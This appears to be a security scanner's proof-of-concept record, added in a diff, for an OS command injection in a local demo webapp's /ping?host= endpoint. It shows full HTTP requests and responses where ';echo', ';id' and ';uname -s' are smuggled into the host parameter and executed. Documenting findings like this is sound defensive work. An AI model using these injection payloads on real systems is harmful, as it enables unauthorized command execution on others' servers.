@@ -1,0 +1,63 @@
+fnd_1daed55f - OS command injection via /ping?host=
+target: http://127.0.0.1:18080
+note: only benign commands (echo, id, uname -s) were executed; nothing was written to the target.
+
+=== 1) baseline ===
+> GET http://127.0.0.1:18080/ping?host=127.0.0.1 HTTP/1.1
+> Host: <target>
+> User-Agent: Go-http-client/1.1
+
+< 200 OK
+< Content-Length: 10
+< Content-Type: text/plain; charset=utf-8
+< Date: Mon, 14 Dec 2026 19:12:38 GMT
+< Server: exocomp-demo-webapp/1.0 Python/3.12.13
+< 
+< [body: 10 bytes]
+127.0.0.1
+
+=== 2) probe A: 127.0.0.1;echo exocomp-probe ===
+> GET http://127.0.0.1:18080/ping?host=127.0.0.1%3Becho+exocomp-probe HTTP/1.1
+> Host: <target>
+> User-Agent: Go-http-client/1.1
+
+< 200 OK
+< Content-Length: 24
+< Content-Type: text/plain; charset=utf-8
+< Date: Mon, 14 Dec 2026 19:12:38 GMT
+< Server: exocomp-demo-webapp/1.0 Python/3.12.13
+< 
+< [body: 24 bytes]
+127.0.0.1
+exocomp-probe
+
+=== 3) probe B: 127.0.0.1;id ===
+> GET http://127.0.0.1:18080/ping?host=127.0.0.1%3Bid HTTP/1.1
+> Host: <target>
+> User-Agent: Go-http-client/1.1
+
+< 200 OK
+< Content-Length: 69
+< Content-Type: text/plain; charset=utf-8
+< Date: Mon, 14 Dec 2026 19:12:38 GMT
+< Server: exocomp-demo-webapp/1.0 Python/3.12.13
+< 
+< [body: 69 bytes]
+127.0.0.1
+uid=65534(nobody) gid=65534(nogroup) groups=65534(nogroup)
+
+=== 4) probe C: 127.0.0.1;uname -s ===
+> GET http://127.0.0.1:18080/ping?host=127.0.0.1%3Buname+-s HTTP/1.1
+> Host: <target>
+> User-Agent: Go-http-client/1.1
+
+< 200 OK
+< Content-Length: 16
+< Content-Type: text/plain; charset=utf-8
+< Date: Mon, 14 Dec 2026 19:12:38 GMT
+< Server: exocomp-demo-webapp/1.0 Python/3.12.13
+< 
+< [body: 16 bytes]
+127.0.0.1
+Linux
+
